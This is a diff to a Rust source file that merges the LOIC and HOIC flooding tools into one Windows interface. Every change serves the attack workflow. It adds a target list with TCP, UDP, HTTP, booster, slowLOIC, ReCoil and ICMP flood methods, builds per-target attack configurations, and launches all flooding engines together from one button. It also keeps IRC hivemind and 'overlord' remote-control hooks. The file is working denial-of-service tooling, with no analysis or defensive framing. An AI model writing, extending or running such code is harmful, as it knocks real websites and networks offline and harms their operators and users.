@@ -1,22 +1,30 @@
+//! Unified LOIC + HOIC single-window interface.
+//!
+//! One window, one target list, one engine controller. Each target row picks
+//! a method: TCP, UDP, HTTP, HTTP + Booster (the HOIC `.hoic` booster engine),
+//! slowLOIC, ReCoil or ICMP. Plain methods run on the LOIC engine; booster
+//! rows run on the HOIC engine with Low/Medium/High socket power. All of them
+//! fire together from the single attack button.
+
 use std::collections::HashMap;
 use std::fs;
-use std::net::{IpAddr, SocketAddr, ToSocketAddrs};
+use std::net::{IpAddr, ToSocketAddrs};
 use std::path::PathBuf;
-use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::atomic::{AtomicU64, Ordering};
 use std::sync::{mpsc, Arc};
-use std::time::{Duration, Instant};
+use std::time::Instant;
 
+use crate::boosterfiles::{discover_boosters, load_booster};
+use crate::common::{parse_int_range, percent_decode, percent_encode};
+use crate::hoic::booster::Booster;
+use crate::hoic::engine as hoic_engine;
 use crate::loic::engine::{AttackController, Config, Protocol, Snapshot};
-use crate::common::{parse_int_range, percent_decode, percent_encode, random_string};
 use crate::loic::irc::{self, IrcEvent};
 use crate::loic::overlord;
 use crate::win32 as w;
 
-const ID_LOCK_URL: i32 = 101;
 const ID_URL: i32 = 102;
-const ID_LOCK_IP: i32 = 103;
 const ID_IP: i32 = 104;
-const ID_TARGET: i32 = 105;
 const ID_TIMEOUT: i32 = 106;
 const ID_SUBSITE: i32 = 107;
 const ID_DATA: i32 = 108;
@@ -53,6 +61,21 @@ const ID_SPEED_LABEL: i32 = 146;
 const ID_SEP_OPTIONS: i32 = 147;
 const ID_SEP_STATUS: i32 = 148;
 
+// Merged target-list + HOIC booster controls.
+const ID_TARGET_LIST: i32 = 150;
+const ID_POWER: i32 = 151;
+const ID_BOOSTER: i32 = 152;
+const ID_ADD_TARGET: i32 = 153;
+const ID_REM_TARGET: i32 = 154;
+const ID_CLEAR_TARGETS: i32 = 155;
+const ID_TLS: i32 = 156;
+const ID_IPV6: i32 = 157;
+const ID_RATE_LIMIT: i32 = 158;
+const ID_JITTER: i32 = 159;
+const ID_OUTPUT_VALUE: i32 = 160;
+const ID_BATTLE_STATUS: i32 = 161;
+const ID_HINT: i32 = 162;
+
 const ID_TIMER: usize = 1;
 const ATTACK_TEXT: &str = "IMMA CHARGIN MAH LAZER";
 const STOP_TEXT: &str = "Stop flooding";
@@ -61,13 +84,17 @@ const KONAMI: [w::WPARAM; 11] = [
     w::VK_LEFT, w::VK_RIGHT, w::VK_B, w::VK_A, w::VK_RETURN,
 ];
 
-const METHODS: [&str; 6] = ["TCP", "UDP", "HTTP", "ReCoil", "slowLOIC", "ICMP"];
+const METHODS: [&str; 7] = ["TCP", "UDP", "HTTP", "HTTP + Booster", "slowLOIC", "ReCoil", "ICMP"];
+const POWERS: [&str; 3] = ["Low", "Medium", "High"];
+const HTTP_BOOSTER: usize = 3;
+const CLIENT_W: i32 = 1068;
+const CLIENT_H: i32 = 658;
 
 const BANNER_W: i32 = 184;
 const BANNER_H: i32 = 463;
-const BANNER_RAW: &[u8] = include_bytes!("../assets/loic_banner.raw");
-const ICON_ICO: &[u8] = include_bytes!("../assets/loic.ico");
-const EULA_TEXT: &str = include_str!("../assets/eula.txt");
+const BANNER_RAW: &[u8] = include_bytes!("assets/loic_banner.raw");
+const ICON_ICO: &[u8] = include_bytes!("assets/loic.ico");
+const EULA_TEXT: &str = include_str!("assets/eula.txt");
 
 fn icon_entry(index: usize) -> (usize, usize) {
     let count = u16::from_le_bytes([ICON_ICO[4], ICON_ICO[5]]) as usize;
@@ -117,12 +144,29 @@ fn is_edit_id(id: i32) -> bool {
             | ID_PORT
             | ID_THREADS
             | ID_SLSP
+            | ID_RATE_LIMIT
+            | ID_JITTER
             | ID_HIVE_SERVER
             | ID_HIVE_PORT
             | ID_HIVE_CHANNEL
             | ID_OL_URL
             | ID_OL_TIME
     )
+}
+
+fn is_combo_id(id: i32) -> bool {
+    matches!(id, ID_METHOD | ID_POWER | ID_BOOSTER)
+}
+
+#[derive(Clone)]
+struct TargetRow {
+    /// Raw target as entered: URL, IP or hostname.
+    raw: String,
+    port: u16,
+    method: usize,
+    power: usize,
+    booster: String,
+    engaging: bool,
 }
 
 struct OverlordRuntime {
@@ -137,6 +181,7 @@ struct App {
     controls: HashMap<i32, isize>,
     bg_brush: isize,
     edit_brush: isize,
+    list_brush: isize,
     btn_brush: isize,
     azure_brush: isize,
     blue_brush: isize,
@@ -146,12 +191,16 @@ struct App {
     black_brush: isize,
     font_label: isize,
     font_attack: isize,
-    font_target: isize,
-    target_ip: String,
-    target_host: String,
+    font_list: isize,
+    font_output: isize,
+    font_status: isize,
     konami_unlocked: bool,
     konami_pos: usize,
-    attack: Option<AttackController>,
+    targets: Vec<TargetRow>,
+    firing: bool,
+    attacks: Vec<AttackController>,
+    hoic_attack: Option<hoic_engine::AttackController>,
+    hoic_total: Arc<AtomicU64>,
     irc: Option<irc::IrcHandle>,
     overlord: OverlordRuntime,
     last_stats: Snapshot,
@@ -399,18 +448,33 @@ fn color_ctl(app: &App, hdc: isize, ctl: isize) -> isize {
         }
         return app.azure_brush;
     }
-    if id == ID_METHOD {
+    if is_combo_id(id) {
         unsafe {
             w::SetBkColor(hdc, w::rgb(24, 48, 64));
             w::SetTextColor(hdc, w::rgb(240, 255, 255));
         }
         return app.edit_brush;
     }
+    if id == ID_TARGET_LIST {
+        unsafe {
+            w::SetBkColor(hdc, w::rgb(6, 14, 20));
+            w::SetTextColor(hdc, w::rgb(240, 255, 255));
+        }
+        return app.list_brush;
+    }
     let enabled = unsafe { w::IsWindowEnabled(ctl) } != 0;
     unsafe {
         w::SetBkColor(hdc, w::rgb(12, 24, 32));
         w::SetBkMode(hdc, w::TRANSPARENT);
-        if enabled {
+        if id == ID_BATTLE_STATUS {
+            if app.firing {
+                w::SetTextColor(hdc, w::rgb(255, 96, 96));
+            } else {
+                w::SetTextColor(hdc, w::rgb(0, 204, 0));
+            }
+        } else if id == ID_OUTPUT_VALUE {
+            w::SetTextColor(hdc, w::rgb(240, 255, 255));
+        } else if enabled {
             w::SetTextColor(hdc, w::rgb(173, 216, 230));
         } else {
             w::SetTextColor(hdc, w::rgb(150, 150, 150));
@@ -478,8 +542,8 @@ unsafe extern "system" fn group_proc(
             let ch = rc.bottom;
             w::FillRect(hdc, &rc, app.bg_brush);
             // Etched border: dark shadow line outside, blue line inside.
-            let mut r = w::RECT { left: 0, top: 5, right: cw, bottom: ch };
-            // Draw border lines except where caption sits.
+            // Top edge sits at y=7 so the 9pt caption above it is never clipped.
+            let top = 7;
             let caption = w::window_text(hwnd);
             let font = app.font_label;
             w::SelectObject(hdc, font);
@@ -488,32 +552,30 @@ unsafe extern "system" fn group_proc(
             w::GetTextExtentPoint32W(hdc, cap_u.as_ptr(), cap_u.len() as i32, &mut cap_size);
             let cap_start = 9;
             let cap_end = cap_start + cap_size.cx + 4;
-            // shadow border (offset 0) and blue border (offset 1), top line interrupted by caption.
             let shadow = app.shadow_brush;
             let blue = app.blue_brush;
-            // left / right (top at y=5, full height)
-            w::FillRect(hdc, &w::RECT { left: 0, top: 5, right: 1, bottom: ch - 1 }, shadow);
-            w::FillRect(hdc, &w::RECT { left: cw - 1, top: 5, right: cw, bottom: ch - 1 }, shadow);
-            w::FillRect(hdc, &w::RECT { left: 1, top: 6, right: 2, bottom: ch - 2 }, blue);
-            w::FillRect(hdc, &w::RECT { left: cw - 2, top: 6, right: cw - 1, bottom: ch - 2 }, blue);
+            // left / right
+            w::FillRect(hdc, &w::RECT { left: 0, top, right: 1, bottom: ch - 1 }, shadow);
+            w::FillRect(hdc, &w::RECT { left: cw - 1, top, right: cw, bottom: ch - 1 }, shadow);
+            w::FillRect(hdc, &w::RECT { left: 1, top: top + 1, right: 2, bottom: ch - 2 }, blue);
+            w::FillRect(hdc, &w::RECT { left: cw - 2, top: top + 1, right: cw - 1, bottom: ch - 2 }, blue);
             // bottom
             w::FillRect(hdc, &w::RECT { left: 1, top: ch - 2, right: cw - 1, bottom: ch - 1 }, shadow);
             w::FillRect(hdc, &w::RECT { left: 1, top: ch - 1, right: cw - 1, bottom: ch }, blue);
-            // top: shadow at y=5, blue at y=6; split around caption
-            w::FillRect(hdc, &w::RECT { left: 0, top: 5, right: cap_start - 1, bottom: 6 }, shadow);
-            w::FillRect(hdc, &w::RECT { left: cap_end + 1, top: 5, right: cw, bottom: 6 }, shadow);
-            w::FillRect(hdc, &w::RECT { left: 1, top: 6, right: cap_start - 1, bottom: 7 }, blue);
-            w::FillRect(hdc, &w::RECT { left: cap_end + 1, top: 6, right: cw - 1, bottom: 7 }, blue);
+            // top: shadow then blue line, split around the caption
+            w::FillRect(hdc, &w::RECT { left: 0, top, right: cap_start - 1, bottom: top + 1 }, shadow);
+            w::FillRect(hdc, &w::RECT { left: cap_end + 1, top, right: cw, bottom: top + 1 }, shadow);
+            w::FillRect(hdc, &w::RECT { left: 1, top: top + 1, right: cap_start - 1, bottom: top + 2 }, blue);
+            w::FillRect(hdc, &w::RECT { left: cap_end + 1, top: top + 1, right: cw - 1, bottom: top + 2 }, blue);
             // caption clear strip + text
             w::FillRect(
                 hdc,
-                &w::RECT { left: cap_start - 1, top: 0, right: cap_end + 1, bottom: 11 },
+                &w::RECT { left: cap_start - 1, top: 0, right: cap_end + 1, bottom: top + 1 },
                 app.bg_brush,
             );
             w::SetBkMode(hdc, w::TRANSPARENT);
             w::SetTextColor(hdc, w::rgb(173, 216, 230));
-            w::TextOutW(hdc, cap_start, 1, cap_u.as_ptr(), cap_u.len() as i32);
-            let _ = r;
+            w::TextOutW(hdc, cap_start, 0, cap_u.as_ptr(), cap_u.len() as i32);
             let _ = r2();
             w::EndPaint(hwnd, &ps);
             0
@@ -542,10 +604,6 @@ unsafe extern "system" fn wndproc(
             let app = &mut *(ptr as *mut App);
             if msg == w::WM_KEYUP {
                 let vk = wparam;
-                if vk == w::VK_F2 {
-                    crate::shell::toggle_mode();
-                    return 0;
-                }
                 if vk == w::VK_F10 {
                     open_ezgrab(app);
                     return 0;
@@ -644,7 +702,7 @@ unsafe extern "system" fn wndproc(
             if ptr != 0 && lparam != 0 {
                 let app = &*(ptr as *const App);
                 let dis = &*(lparam as *const w::DRAWITEMSTRUCT);
-                if dis.CtlID as i32 == ID_METHOD {
+                if is_combo_id(dis.CtlID as i32) {
                     draw_combo(app, dis);
                 } else {
                     draw_button(app, dis);
@@ -659,9 +717,6 @@ unsafe extern "system" fn wndproc(
             if ptr != 0 {
                 let app = &mut *(ptr as *mut App);
                 let id = (wparam & 0xFFFF) as i32;
-                if crate::shell::handle_command(id) {
-                    return 0;
-                }
                 let code = ((wparam >> 16) & 0xFFFF) as u16;
                 handle_command(app, id, code);
             }
@@ -695,8 +750,12 @@ unsafe extern "system" fn wndproc(
             let ptr = w::GetWindowLongPtrW(hwnd, w::GWLP_USERDATA);
             if ptr != 0 {
                 let app = &mut *(ptr as *mut App);
-                if let Some(mut a) = app.attack.take() {
+                for a in app.attacks.drain(..) {
+                    let mut a = a;
                     a.stop();
+                }
+                if let Some(mut h) = app.hoic_attack.take() {
+                    h.stop();
                 }
                 if let Some(h) = app.irc.take() {
                     h.stop.store(true, Ordering::Relaxed);
@@ -756,35 +815,122 @@ fn method_index(app: &App) -> usize {
     }
 }
 
-fn update_controls_for_method(app: &App, idx: usize) {
-    let set = |id: i32, on: bool| {
-        w::EnableWindow(ctrl(app, id), if on { 1 } else { 0 });
-    };
-    set(ID_MSGRANDOM, idx <= 1 || idx == 5);
-    set(ID_DATA, idx <= 1);
-    set(ID_RANDOM, idx >= 2 && idx != 5);
-    set(ID_SUBSITE, idx >= 2 && idx != 5);
-    set(ID_SLSP, idx >= 3);
-    set(ID_USEGZIP, idx >= 2 && idx != 5);
-    set(ID_WAIT, idx != 4 && idx != 5);
-    set(ID_USEGET, idx == 2 || idx == 4);
+fn method_hive_name(idx: usize) -> &'static str {
+    match idx {
+        0 => "TCP",
+        1 => "UDP",
+        2 | 3 => "HTTP",
+        4 => "slowLOIC",
+        5 => "ReCoil",
+        6 => "ICMP",
+        _ => "HTTP",
+    }
 }
+
+fn method_label(idx: usize) -> &'static str {
+    METHODS.get(idx).copied().unwrap_or("TCP")
+}
+
+fn power_label(idx: usize) -> &'static str {
+    POWERS.get(idx).copied().unwrap_or("Low")
+}
+
+fn update_controls_for_method(app: &App, idx: usize) {
+    let firing = app.firing;
+    let set = |id: i32, on: bool| {
+        w::EnableWindow(ctrl(app, id), if on && !firing { 1 } else { 0 });
+    };
+    let tcp_udp = idx <= 1;
+    let booster = idx == HTTP_BOOSTER;
+    let http_ish = matches!(idx, 2 | 3 | 4 | 5);
+    set(ID_MSGRANDOM, tcp_udp || idx == 6);
+    set(ID_DATA, tcp_udp);
+    set(ID_RANDOM, http_ish && !booster);
+    set(ID_SUBSITE, http_ish && !booster);
+    set(ID_USEGZIP, http_ish && !booster);
+    set(ID_USEGET, idx == 2 || idx == 4);
+    set(ID_WAIT, idx != 4 && idx != 6 && !booster);
+    set(ID_SLSP, idx >= 4 && !booster);
+    set(ID_POWER, booster);
+    set(ID_BOOSTER, booster);
+}
+
+const LOCK_IDS: [i32; 23] = [
+    ID_URL,
+    ID_IP,
+    ID_PORT,
+    ID_TIMEOUT,
+    ID_SUBSITE,
+    ID_DATA,
+    ID_METHOD,
+    ID_THREADS,
+    ID_SLSP,
+    ID_WAIT,
+    ID_RANDOM,
+    ID_MSGRANDOM,
+    ID_USEGET,
+    ID_USEGZIP,
+    ID_POWER,
+    ID_BOOSTER,
+    ID_ADD_TARGET,
+    ID_REM_TARGET,
+    ID_CLEAR_TARGETS,
+    ID_TLS,
+    ID_IPV6,
+    ID_RATE_LIMIT,
+    ID_JITTER,
+];
 
 fn lock_controls(app: &App, locked: bool) {
     let enable = if locked { 0 } else { 1 };
-    for id in [
-        ID_USEGZIP,
-        ID_USEGET,
-        ID_MSGRANDOM,
-        ID_RANDOM,
-        ID_METHOD,
-        ID_WAIT,
-        ID_SLSP,
-    ] {
+    for id in LOCK_IDS {
         w::EnableWindow(ctrl(app, id), enable);
     }
     if !locked {
         update_controls_for_method(app, method_index(app));
+    }
+}
+
+fn truncate_chars(s: &str, max: usize) -> String {
+    let mut out: String = s.chars().take(max).collect();
+    if s.chars().count() > max {
+        out.pop();
+        out.push('~');
+    }
+    out
+}
+
+fn format_row(row: &TargetRow) -> String {
+    format!(
+        "{:<40} {:<15} {:<6} {:<18} {:<9}",
+        truncate_chars(&row.raw, 40),
+        method_label(row.method),
+        power_label(row.power),
+        truncate_chars(&row.booster, 18),
+        if row.engaging { "ENGAGING" } else { "READY" }
+    )
+}
+
+fn refresh_target_list(app: &App) {
+    let lb = ctrl(app, ID_TARGET_LIST);
+    if lb == 0 {
+        return;
+    }
+    let sel = unsafe { w::SendMessageW(lb, w::LB_GETCURSEL, 0, 0) };
+    unsafe {
+        w::SendMessageW(lb, w::LB_RESETCONTENT, 0, 0);
+    }
+    for row in &app.targets {
+        let mut u: Vec<u16> = format_row(row).encode_utf16().collect();
+        u.push(0);
+        unsafe {
+            w::SendMessageW(lb, w::LB_ADDSTRING, 0, u.as_ptr() as w::LPARAM);
+        }
+    }
+    if sel >= 0 && (sel as usize) < app.targets.len() {
+        unsafe {
+            w::SendMessageW(lb, w::LB_SETCURSEL, sel as w::WPARAM, 0);
+        }
     }
 }
 
@@ -800,14 +946,31 @@ fn handle_command(app: &mut App, id: i32, code: u16) {
                 on_attack_click(app);
             }
         }
-        ID_LOCK_URL => {
+        ID_ADD_TARGET => {
             if code == w::BN_CLICKED {
-                lock_on_url(app, false);
+                match row_from_fields(app) {
+                    Ok(row) => {
+                        app.targets.push(row);
+                        refresh_target_list(app);
+                    }
+                    Err(msg) => wtf(app, &msg),
+                }
             }
         }
-        ID_LOCK_IP => {
+        ID_REM_TARGET => {
             if code == w::BN_CLICKED {
-                lock_on_ip(app, false);
+                let lb = ctrl(app, ID_TARGET_LIST);
+                let sel = unsafe { w::SendMessageW(lb, w::LB_GETCURSEL, 0, 0) };
+                if sel >= 0 && (sel as usize) < app.targets.len() {
+                    app.targets.remove(sel as usize);
+                    refresh_target_list(app);
+                }
+            }
+        }
+        ID_CLEAR_TARGETS => {
+            if code == w::BN_CLICKED {
+                app.targets.clear();
+                refresh_target_list(app);
             }
         }
         ID_HIVE_ON => {
@@ -836,61 +999,123 @@ fn handle_command(app: &mut App, id: i32, code: u16) {
     }
 }
 
-fn on_attack_click(app: &mut App) {
-    if app.attack.is_some() {
-        if let Some(mut a) = app.attack.take() {
-            a.stop();
-        }
-        w::set_window_text(ctrl(app, ID_ATTACK), ATTACK_TEXT);
-        lock_controls(app, false);
-        return;
+/// Parses `scheme://host[:port]/path` into (host, optional port, path).
+fn split_url(raw: &str) -> (String, Option<u16>, String) {
+    let mut s = raw.trim().to_string();
+    let lower = s.to_ascii_lowercase();
+    if let Some(pos) = lower.find("://") {
+        s = s[pos + 3..].to_string();
     }
-    match read_config(app) {
-        Err(msg) => wtf(app, &msg),
-        Ok(cfg) => {
-            w::set_window_text(ctrl(app, ID_ATTACK), STOP_TEXT);
-            lock_controls(app, true);
-            app.attack = Some(AttackController::start(cfg));
+    let (authority_full, path) = match s.find(['/', '?', '#']) {
+        Some(i) => (s[..i].to_string(), s[i..].to_string()),
+        None => (s.clone(), "/".to_string()),
+    };
+    let authority = authority_full
+        .split(['?', '#'])
+        .next()
+        .unwrap_or("")
+        .to_string();
+    let (host, port) = if authority.starts_with('[') {
+        if let Some(end) = authority.find(']') {
+            let host = authority[..=end].to_string();
+            let rest = &authority[end + 1..];
+            let port = rest.strip_prefix(':').and_then(|p| p.parse::<u16>().ok());
+            (host, port)
+        } else {
+            (authority, None)
         }
+    } else if let Some((h, p)) = authority.rsplit_once(':') {
+        if let Ok(port) = p.parse::<u16>() {
+            (h.to_string(), Some(port))
+        } else {
+            (authority, None)
+        }
+    } else {
+        (authority, None)
+    };
+    let path = if path.is_empty() { "/".to_string() } else { path };
+    (host, port, path)
+}
+
+fn ensure_url_scheme(raw: &str) -> String {
+    let l = raw.trim().to_ascii_lowercase();
+    if l.starts_with("http://") || l.starts_with("https://") {
+        raw.trim().to_string()
+    } else {
+        format!("http://{}", raw.trim())
     }
 }
 
-fn read_config(app: &App) -> Result<Config, String> {
-    let port_s = w::window_text(ctrl(app, ID_PORT));
-    let port = parse_int_range(&port_s, 0, 65535)
-        .ok_or_else(|| "I don't think ports are supposed to be written like THAT.".to_string())?;
-    let max_threads = if app.konami_unlocked { 1337 } else { 1000 };
-    let threads_s = w::window_text(ctrl(app, ID_THREADS));
-    let threads = parse_int_range(&threads_s, 1, max_threads).ok_or_else(|| {
-        "What on earth made you put THAT in the threads field?".to_string()
-    })?;
-    let target_text = w::window_text(ctrl(app, ID_TARGET));
-    if app.target_ip.is_empty()
-        || app.target_host.is_empty()
-        || target_text == "N O N E !"
-    {
+/// Builds one target row from the entry fields at the top of the window.
+fn row_from_fields(app: &App) -> Result<TargetRow, String> {
+    let url = w::window_text(ctrl(app, ID_URL)).trim().to_string();
+    let ip = w::window_text(ctrl(app, ID_IP)).trim().to_string();
+    let idx = method_index(app);
+    let raw = if matches!(idx, 2 | 3) {
+        if !url.is_empty() {
+            url
+        } else {
+            ip
+        }
+    } else if !ip.is_empty() {
+        ip
+    } else {
+        url
+    };
+    if raw.is_empty() {
         return Err("Select a target.".into());
     }
-    let idx = method_index(app);
-    let method_name = METHODS.get(idx).copied().unwrap_or("None");
-    let protocol = Protocol::parse(method_name);
-    if protocol == Protocol::None {
-        return Err("Select a proper attack method.".into());
+    let port_s = w::window_text(ctrl(app, ID_PORT));
+    let port = parse_int_range(&port_s, 0, 65535)
+        .ok_or_else(|| "I don't think ports are supposed to be written like THAT.".to_string())?
+        as u16;
+    // A URL with an explicit port wins over the port field.
+    let mut row_port = port;
+    let mut display = raw.clone();
+    if raw.to_ascii_lowercase().contains("://") {
+        let (host, url_port, _path) = split_url(&raw);
+        if let Some(p) = url_port {
+            row_port = p;
+            if !raw.to_ascii_lowercase().starts_with("https://") {
+                let keep_path = split_url(&raw).2;
+                display = if keep_path == "/" {
+                    format!("http://{}:{}", host, p)
+                } else {
+                    format!("http://{}:{}{}", host, p, keep_path)
+                };
+            }
+        }
     }
-    let data = w::window_text(ctrl(app, ID_DATA))
-        .replace("\\r", "\r")
-        .replace("\\n", "\n");
-    if data.is_empty() && (protocol == Protocol::Tcp || protocol == Protocol::Udp) {
-        return Err(
-            "Gonna spam with no contents? You're a wise fellow, aren't ya? o.O".into(),
-        );
-    }
-    let subsite = w::window_text(ctrl(app, ID_SUBSITE));
-    let needs_subsite =
-        matches!(protocol, Protocol::Http | Protocol::SlowLoic | Protocol::ReCoil);
-    if needs_subsite && !subsite.starts_with('/') {
-        return Err("You have to enter a subsite (for example \"/\")".into());
-    }
+    let power = w::combo_selection(ctrl(app, ID_POWER)).max(0) as usize;
+    let bsel = w::combo_selection(ctrl(app, ID_BOOSTER));
+    let booster = if bsel >= 0 {
+        combo_item_text(ctrl(app, ID_BOOSTER), bsel)
+    } else {
+        "GenericBoost.hoic".to_string()
+    };
+    Ok(TargetRow {
+        raw: display,
+        port: row_port,
+        method: idx,
+        power: power.min(2),
+        booster,
+        engaging: false,
+    })
+}
+
+struct AttackPlan {
+    loic: Vec<Config>,
+    hoic_specs: Vec<hoic_engine::TargetSpec>,
+    hoic_boosters: Vec<Option<Booster>>,
+    threads: usize,
+}
+
+fn build_attack_plan(app: &App) -> Result<AttackPlan, String> {
+    let max_threads = if app.konami_unlocked { 1337 } else { 1000 };
+    let threads_s = w::window_text(ctrl(app, ID_THREADS));
+    let threads = parse_int_range(&threads_s, 1, max_threads)
+        .ok_or_else(|| "What on earth made you put THAT in the threads field?".to_string())?
+        as usize;
     let timeout_s = w::window_text(ctrl(app, ID_TIMEOUT));
     let mut timeout = timeout_s.trim().parse::<i64>().unwrap_or(0);
     if timeout < 1 {
@@ -900,12 +1125,23 @@ fn read_config(app: &App) -> Result<Config, String> {
         timeout = 30;
         w::set_window_text(ctrl(app, ID_TIMEOUT), "30");
     }
-    let wait = w::is_checked(ctrl(app, ID_WAIT));
+    let data = w::window_text(ctrl(app, ID_DATA))
+        .replace("\\r", "\r")
+        .replace("\\n", "\n");
+    let subsite = w::window_text(ctrl(app, ID_SUBSITE));
+    let need_data = app.targets.iter().any(|r| r.method <= 1);
+    let need_subsite = app.targets.iter().any(|r| matches!(r.method, 2 | 4 | 5));
+    if need_data && data.is_empty() {
+        return Err(
+            "Gonna spam with no contents? You're a wise fellow, aren't ya? o.O".into(),
+        );
+    }
+    if need_subsite && !subsite.starts_with('/') {
+        return Err("You have to enter a subsite (for example \"/\")".into());
+    }
     let slsp_s = w::window_text(ctrl(app, ID_SLSP));
-    let slsp = if matches!(
-        protocol,
-        Protocol::SlowLoic | Protocol::ReCoil | Protocol::Icmp
-    ) {
+    let strict_slsp = app.targets.iter().any(|r| matches!(r.method, 4 | 5 | 6));
+    let slsp = if strict_slsp {
         let v = slsp_s.trim().parse::<i64>().unwrap_or(0);
         if v < 1 {
             return Err("A number is fine too!".into());
@@ -915,24 +1151,175 @@ fn read_config(app: &App) -> Result<Config, String> {
         slsp_s.trim().parse::<usize>().unwrap_or(25)
     };
     let delay = w::trackbar_pos(ctrl(app, ID_SPEED));
-    Ok(Config {
-        target_ip: app.target_ip.clone(),
-        target_host: app.target_host.clone(),
-        port: port as u16,
-        protocol,
-        threads: threads as usize,
-        delay,
-        timeout: timeout as u32,
-        subsite,
-        data,
-        wait_reply: wait,
-        random_sub: w::is_checked(ctrl(app, ID_RANDOM)),
-        random_msg: w::is_checked(ctrl(app, ID_MSGRANDOM)),
-        use_get: w::is_checked(ctrl(app, ID_USEGET)),
-        gzip: w::is_checked(ctrl(app, ID_USEGZIP)),
-        socks_per_thread: slsp.max(1),
-        ..Config::default()
-    })
+    let wait = w::is_checked(ctrl(app, ID_WAIT));
+    let random_sub = w::is_checked(ctrl(app, ID_RANDOM));
+    let random_msg = w::is_checked(ctrl(app, ID_MSGRANDOM));
+    let use_get = w::is_checked(ctrl(app, ID_USEGET));
+    let gzip = w::is_checked(ctrl(app, ID_USEGZIP));
+    let tls = w::is_checked(ctrl(app, ID_TLS));
+    let ipv6 = w::is_checked(ctrl(app, ID_IPV6));
+    let rate_limit = w::window_text(ctrl(app, ID_RATE_LIMIT))
+        .trim()
+        .parse::<u32>()
+        .unwrap_or(0);
+    let jitter_ms = w::window_text(ctrl(app, ID_JITTER))
+        .trim()
+        .parse::<u64>()
+        .unwrap_or(0);
+
+    let mut plan = AttackPlan {
+        loic: Vec::new(),
+        hoic_specs: Vec::new(),
+        hoic_boosters: Vec::new(),
+        threads,
+    };
+    for row in &app.targets {
+        if row.method == HTTP_BOOSTER {
+            let booster = load_booster(&row.booster).ok_or_else(|| {
+                format!("Booster \"{}\" was not found next to the program.", row.booster)
+            })?;
+            plan.hoic_specs.push(hoic_engine::TargetSpec {
+                url: ensure_url_scheme(&row.raw),
+                power: row.power as i32,
+                booster: row.booster.clone(),
+            });
+            plan.hoic_boosters.push(Some(booster));
+            continue;
+        }
+        let raw = row.raw.trim();
+        let (host, url_port, path) = if raw.to_ascii_lowercase().contains("://") {
+            split_url(raw)
+        } else if raw.parse::<IpAddr>().is_ok() {
+            (raw.to_string(), None, "/".to_string())
+        } else if let Some((h, p)) = raw.rsplit_once(':') {
+            if let Ok(pp) = p.parse::<u16>() {
+                (h.to_string(), Some(pp), "/".to_string())
+            } else {
+                (raw.to_string(), None, "/".to_string())
+            }
+        } else {
+            (raw.to_string(), None, "/".to_string())
+        };
+        let host_clean = host.trim_matches(['[', ']']).to_string();
+        let target_ip = if host_clean.parse::<IpAddr>().is_ok() {
+            host_clean.clone()
+        } else {
+            String::new()
+        };
+        let port = url_port.unwrap_or(row.port);
+        let protocol = match row.method {
+            0 => Protocol::Tcp,
+            1 => Protocol::Udp,
+            2 => Protocol::Http,
+            4 => Protocol::SlowLoic,
+            5 => Protocol::ReCoil,
+            6 => Protocol::Icmp,
+            _ => Protocol::Http,
+        };
+        let row_subsite = if path != "/" && !path.is_empty() {
+            path
+        } else {
+            subsite.clone()
+        };
+        plan.loic.push(Config {
+            target_ip,
+            target_host: host_clean,
+            port,
+            protocol,
+            threads,
+            delay,
+            timeout: timeout as u32,
+            subsite: row_subsite,
+            data: data.clone(),
+            wait_reply: wait,
+            random_sub,
+            random_msg,
+            use_get,
+            gzip,
+            socks_per_thread: slsp.max(1),
+            tls,
+            ipv6,
+            rate_limit,
+            jitter_ms,
+            ..Config::default()
+        });
+    }
+    Ok(plan)
+}
+
+fn start_attack(app: &mut App) -> Result<(), String> {
+    let plan = build_attack_plan(app)?;
+    for a in app.attacks.drain(..) {
+        let mut a = a;
+        a.stop();
+    }
+    if let Some(mut h) = app.hoic_attack.take() {
+        h.stop();
+    }
+    for cfg in plan.loic {
+        app.attacks.push(AttackController::start(cfg));
+    }
+    if !plan.hoic_specs.is_empty() {
+        app.hoic_total.store(0, Ordering::Relaxed);
+        let ctl = hoic_engine::AttackController::start(
+            plan.hoic_specs,
+            plan.hoic_boosters,
+            plan.threads,
+            app.hoic_total.clone(),
+        );
+        app.hoic_attack = Some(ctl);
+    } else {
+        app.hoic_total.store(0, Ordering::Relaxed);
+    }
+    app.firing = true;
+    for r in &mut app.targets {
+        r.engaging = true;
+    }
+    refresh_target_list(app);
+    w::set_window_text(ctrl(app, ID_ATTACK), STOP_TEXT);
+    w::set_window_text(ctrl(app, ID_BATTLE_STATUS), "ENGAGING TARGETS");
+    lock_controls(app, true);
+    Ok(())
+}
+
+fn stop_attack(app: &mut App) {
+    for a in app.attacks.drain(..) {
+        let mut a = a;
+        a.stop();
+    }
+    if let Some(mut h) = app.hoic_attack.take() {
+        h.stop();
+    }
+    app.firing = false;
+    for r in &mut app.targets {
+        r.engaging = false;
+    }
+    refresh_target_list(app);
+    w::set_window_text(ctrl(app, ID_ATTACK), ATTACK_TEXT);
+    w::set_window_text(ctrl(app, ID_BATTLE_STATUS), "STANDING BY");
+    lock_controls(app, false);
+}
+
+fn on_attack_click(app: &mut App) {
+    if app.firing {
+        stop_attack(app);
+        return;
+    }
+    if app.targets.is_empty() {
+        match row_from_fields(app) {
+            Ok(row) => {
+                app.targets.push(row);
+                refresh_target_list(app);
+            }
+            Err(msg) => {
+                wtf(app, &msg);
+                return;
+            }
+        }
+    }
+    if let Err(msg) = start_attack(app) {
+        wtf(app, &msg);
+    }
 }
 
 fn lock_on_ip(app: &mut App, silent: bool) {
@@ -946,14 +1333,7 @@ fn lock_on_ip(app: &mut App, silent: bool) {
     }
     match tip.parse::<IpAddr>() {
         Ok(ip) => {
-            let s = ip.to_string();
-            w::set_window_text(ctrl(app, ID_TARGET), &s);
-            app.target_ip = s.clone();
-            app.target_host = if s.contains(':') {
-                format!("[{}]", s.trim_matches(['[', ']']))
-            } else {
-                s
-            };
+            w::set_window_text(ctrl(app, ID_IP), &ip.to_string());
         }
         Err(_) => {
             if !silent {
@@ -995,7 +1375,7 @@ fn lock_on_url(app: &mut App, silent: bool) {
         }
         return;
     }
-    let addrs: Vec<SocketAddr> = match (host.as_str(), 0u16).to_socket_addrs() {
+    let addrs: Vec<std::net::SocketAddr> = match (host.as_str(), 0u16).to_socket_addrs() {
         Ok(iter) => iter.collect(),
         Err(_) => Vec::new(),
     };
@@ -1005,12 +1385,7 @@ fn lock_on_url(app: &mut App, silent: bool) {
         }
         return;
     }
-    let pick = addrs[(crate::common::random_u64() % addrs.len() as u64) as usize];
-    let ip = pick.ip().to_string();
-    w::set_window_text(ctrl(app, ID_TARGET), &ip);
     w::set_window_text(ctrl(app, ID_URL), &host);
